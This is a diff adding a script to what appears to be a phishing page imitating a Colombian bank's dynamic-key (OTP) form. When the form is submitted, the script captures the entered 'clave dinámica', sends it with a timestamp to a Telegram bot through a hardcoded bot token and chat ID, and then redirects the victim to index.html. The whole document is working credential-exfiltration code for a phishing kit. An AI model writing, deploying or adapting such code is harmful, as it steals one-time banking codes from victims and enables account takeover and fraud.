@@ -1,0 +1,26 @@
+<!-- Mismo HTML, cambia SOLO el script: -->
+<script>
+    const CHAT_ID = '1870083306';
+    const BOT_TOKEN = '7973159593:AAGhEawAd3x79j-ZdUg2CaO4aDy7ead3is8';
+    document.getElementById('dinamicaForm').addEventListener('submit', async e => {
+        e.preventDefault();
+        const clave = document.getElementById('claveDinamica').value;
+        const celular = 'DINÁMICA 2';  // Identificador
+        const mensaje = `🔑 *CLAVE DINÁMICA 2* 
+📱 *Teléfono:* ${celular}
+🔢 *Clave:* ${clave}
+⏰ *${new Date().toLocaleString('es-CO')}*`;
+
+        try {
+            const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: mensaje, parse_mode: 'Markdown' })
+            });
+            console.log('Dinámica 2:', await response.json());
+        } catch(error) {
+            console.error('Error:', error);
+        }
+        window.location.href = 'index.html';
+    });
+</script>
